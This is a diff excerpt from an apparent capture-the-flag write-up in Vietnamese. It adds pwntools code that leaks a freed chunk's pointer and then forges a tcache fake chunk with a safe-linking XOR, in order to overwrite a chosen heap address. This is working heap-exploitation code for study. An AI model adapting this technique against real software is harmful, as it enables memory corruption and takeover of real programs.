@@ -139,6 +139,32 @@ for i in range(2):
     p.sendafter(b'password',f'{i}'.encode())
     p.sendlineafter(b'choice:',b'8')
 ```
+Tìm lại name và password của các chunk đã giải phóng bằng `show_list_of_accounts()`:
+```py
+p.sendlineafter(b'choice:',b'2')
+p.sendafter(b'username',b'2')
+p.sendafter(b'password',b'2')
+p.sendlineafter(b'choice:',b'6')
+p.recvuntil(b'Phone: 2')
+p.recvuntil(b'Username: ')
+name1=u64(p.recv(6)+b'\x00\x00')
+print(hex(name1))
+```
+Fake chunk đến địa chỉ muốn ghi đè:
+```py
+pos=heap_leak+0x100
+user0=heap_leak+0xa0
+xor=user0^((pos)>>12)
+log.info('fake chunk:'+hex(user0))
+p.sendlineafter(b'choice:',b'7')
+p.sendafter(b'username',p64(name1))
+p.sendafter(b'password',b'1')
+p.sendlineafter(b'choice:',b'4')
+p.sendafter(b'username:',p64(xor))
+p.sendafter(b'password:',b'1')
+p.sendafter(b'number:',b'1')
+```
+
 <br>
 
 <img width="927" height="252" alt="image5" src="https://github.com/user-attachments/assets/fd0576b8-386d-46d1-8049-63166f6d6755" />
